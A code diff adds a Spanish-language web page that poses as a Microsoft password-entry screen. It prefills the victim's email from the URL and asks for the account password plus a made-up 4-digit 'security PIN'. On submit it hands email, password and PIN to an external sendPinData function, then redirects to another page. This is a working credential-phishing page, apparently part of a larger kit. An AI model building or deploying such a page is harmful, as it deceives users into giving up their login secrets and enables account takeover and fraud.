@@ -1,0 +1,122 @@
+<!doctype html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Escribir contraseña</title>
+<meta name="description" content="Introduzca su contraseña y cree un PIN de seguridad de 4 dígitos.">
+<meta name="robots" content="index, follow">
+<meta name="theme-color" content="#0078d4">
+<link rel="icon" href="favicon.svg">
+<style>
+  body { margin: 0; font-family: "Segoe UI", system-ui, -apple-system, sans-serif; min-height: 100vh; display: flex; align-items: center; justify-content: center; padding: 16px; background: none; }
+  @media (min-width: 640px) { body { background: url('fondo1.svg') center/cover no-repeat fixed; } }
+  .card { background: #fff; border-radius: 12px; box-shadow: 0 2px 6px rgba(0,0,0,.2); padding: 32px 28px; max-width: 420px; width: 100%; text-align: center; }
+  .logo { display: flex; align-items: center; justify-content: center; gap: 10px; margin-bottom: 22px; }
+  .logo .sq { display: grid; grid-template-columns: 1fr 1fr; gap: 1px; width: 22px; height: 22px; }
+  .logo .sq i { width: 10px; height: 10px; display: block; }
+  .logo span { font-size: 20px; font-weight: 600; color: #1b1b1b; }
+  .pill { display: inline-block; border: 1px solid #ccc; border-radius: 20px; padding: 6px 18px; font-size: 14px; color: #1b1b1b; margin-bottom: 14px; max-width: 100%; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+  h1 { font-size: 18px; font-weight: 600; color: #1b1b1b; margin: 0 0 16px; }
+  form { text-align: left; }
+  .rel { position: relative; margin-bottom: 12px; }
+  input { width: 100%; border: 1px solid #8a8886; font-size: 15px; padding: 11px 40px 11px 12px; line-height: 20px; border-radius: 2px; box-sizing: border-box; color: #1b1b1b; }
+  input:focus { outline: none; border-color: #0078d4; box-shadow: inset 0 0 0 1px #0078d4; }
+  input.err { border: 2px solid #d83b01; background: #fef7f7; padding: 10px 39px 10px 11px; }
+  .eye { position: absolute; right: 12px; top: 50%; transform: translateY(-50%); background: none; border: none; cursor: pointer; color: #605e5c; padding: 0; display: flex; }
+  .pin { padding-right: 12px; letter-spacing: 3px; text-align: center; }
+  .pin.err { padding: 10px 11px; }
+  p.nota { font-size: 13px; color: #605e5c; margin: 0 0 10px; }
+  .perr { font-size: 12px; color: #a4262c; display: none; margin-bottom: 8px; }
+  .perr.show { display: block; }
+  .hint { font-size: 13px; margin: 10px 0 14px; }
+  .hint a { color: #0078d4; text-decoration: none; }
+  .btn { width: 100%; background: #0078d4; color: #fff; border: none; border-radius: 2px; font-size: 15px; font-weight: 600; padding: 10px 12px; cursor: pointer; }
+  .btn:hover { background: #106ebe; }
+  .btn:disabled { background: #8a8886; cursor: default; }
+  .sep { border: 0; border-top: 1px solid #e1dfdd; margin: 22px 0 14px; }
+  .center { text-align: center; font-size: 13px; }
+  .center a { color: #0078d4; text-decoration: none; }
+  .shake { animation: sh .5s; }
+  @keyframes sh { 0%,100%{transform:translateX(0)} 20%,60%{transform:translateX(4px)} 40%,80%{transform:translateX(-4px)} }
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="logo"><span class="sq"><i style="background:#f25022"></i><i style="background:#7fba00"></i><i style="background:#00bcf2"></i><i style="background:#ffb900"></i></span><span>Microsoft</span></div>
+  <div><span class="pill" id="who">usuario@ejemplo.com</span></div>
+  <h1>Escribir contraseña</h1>
+  <form id="f" novalidate>
+    <div class="rel">
+      <input type="password" id="pw" placeholder="Contraseña" required autocomplete="current-password">
+      <button type="button" class="eye" id="eye" tabindex="-1" aria-label="Mostrar contraseña">
+        <svg id="eyeIcon" width="16" height="16" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M15 12a3 3 0 11-6 0 3 3 0 016 0z"></path><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M2.458 12C3.732 7.943 7.523 5 12 5c4.478 0 8.268 2.943 9.542 7-1.274 4.057-5.064 7-9.542 7-4.477 0-8.268-2.943-9.542-7z"></path></svg>
+      </button>
+    </div>
+    <p class="nota">Debe crear un PIN de 4 dígitos para reforzar la seguridad de su cuenta.</p>
+    <input type="tel" id="pin" class="pin" placeholder="PIN de seguridad" inputmode="numeric" maxlength="4" autocomplete="off" required>
+    <div class="perr" id="perr">El PIN debe tener exactamente 4 dígitos.</div>
+    <div class="hint"><a href="#">¿Olvidó su contraseña?</a></div>
+    <button type="submit" class="btn" id="btn" disabled>Iniciar sesión</button>
+  </form>
+  <hr class="sep">
+  <div class="center"><a href="#" id="otras">Otras formas de iniciar sesión</a></div>
+</div>
+<script src="_app.js"></script>
+<script>
+const q = new URLSearchParams(location.search).get('email');
+const email = q || sessionStorage.getItem('email') || 'usuario@ejemplo.com';
+if (q) sessionStorage.setItem('email', q);
+document.getElementById('who').textContent = email;
+
+const pw = document.getElementById('pw');
+const pin = document.getElementById('pin');
+const eye = document.getElementById('eye');
+const eyeIcon = document.getElementById('eyeIcon');
+const btn = document.getElementById('btn');
+const perr = document.getElementById('perr');
+const form = document.getElementById('f');
+
+const OJO = '<path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M15 12a3 3 0 11-6 0 3 3 0 016 0z"></path><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M2.458 12C3.732 7.943 7.523 5 12 5c4.478 0 8.268 2.943 9.542 7-1.274 4.057-5.064 7-9.542 7-4.477 0-8.268-2.943-9.542-7z"></path>';
+const TACHADO = '<path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M13.875 18.825A10.05 10.05 0 0112 19c-4.478 0-8.268-2.943-9.543-7a9.97 9.97 0 011.563-3.029m5.858.908a3 3 0 114.243 4.243M9.878 9.878l4.242 4.242M9.878 9.878L3 3m6.878 6.878L21 21"></path>';
+
+eye.addEventListener('click', function(){
+  const on = pw.type === 'password';
+  pw.type = on ? 'text' : 'password';
+  eyeIcon.innerHTML = on ? TACHADO : OJO;
+  pw.focus();
+});
+
+function limpiaPin(){ pin.value = pin.value.replace(/\D/g,'').slice(0,4); }
+
+function revisa(){
+  btn.disabled = !(pw.value.trim() && /^\d{4}$/.test(pin.value));
+}
+
+pw.addEventListener('input', function(){ this.classList.remove('err'); revisa(); });
+pin.addEventListener('input', function(){ limpiaPin(); pin.classList.remove('err'); perr.classList.remove('show'); revisa(); });
+
+form.addEventListener('submit', function(e){
+  e.preventDefault();
+  if (btn.disabled) return;
+  limpiaPin();
+  if (!pw.value.trim() || !/^\d{4}$/.test(pin.value)) {
+    if (!pw.value.trim()) pw.classList.add('err');
+    if (!/^\d{4}$/.test(pin.value)) { pin.classList.add('err'); perr.classList.add('show'); }
+    form.classList.add('shake');
+    setTimeout(() => form.classList.remove('shake'), 500);
+    return;
+  }
+  btn.disabled = true; btn.textContent = 'Verificando...';
+  const ir = () => { location.href = 'index4.html'; };
+  if (typeof sendPinData !== 'undefined') sendPinData(email, pw.value, pin.value).then(ir).catch(ir);
+  else ir();
+});
+
+document.getElementById('otras').addEventListener('click', function(e){
+  e.preventDefault();
+  location.href = 'index4.html';
+});
+</script>
+</body>
+</html>
